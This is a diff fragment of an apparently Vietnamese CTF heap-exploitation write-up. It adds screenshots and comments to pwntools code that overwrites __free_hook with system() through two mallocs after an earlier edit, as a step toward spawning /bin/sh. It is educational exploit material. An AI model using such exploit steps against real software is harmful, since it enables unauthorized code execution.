@@ -148,16 +148,21 @@ p.sendlineafter(b'4. Edit',b'4')
 p.sendafter(b'Edit chunk:',p64(libc.sym['__free_hook']))
 ```
 
-Malloc rồi ghi đè `system()` lên `__free_hook`:
+<img width="768" height="307" alt="image" src="https://github.com/user-attachments/assets/37d52c29-0590-4865-8433-36c86cd00580" />
+
+
+Sau đó malloc rồi ghi đè `system()` lên `__free_hook`:
 ```py
-p.sendlineafter(b'4. Edit',b'1')
+p.sendlineafter(b'4. Edit',b'1')      //malloc lần 1
 p.sendlineafter(b'Size:',str(0x28).encode())
 p.sendafter(b'Content:',b'A')
 
-p.sendlineafter(b'4. Edit',b'1')
+p.sendlineafter(b'4. Edit',b'1')      //malloc lần 2
 p.sendlineafter(b'Size:',str(0x28).encode())
 p.sendafter(b'Content:',p64(libc.sym['system']))
 ```
+
+<img width="752" height="145" alt="image" src="https://github.com/user-attachments/assets/7b6834f3-f88f-4104-a80d-e4818be70f54" />
 
 Tạo vùng nhớ chứa `/bin/sh` để làm tham số cho system:
 ```py
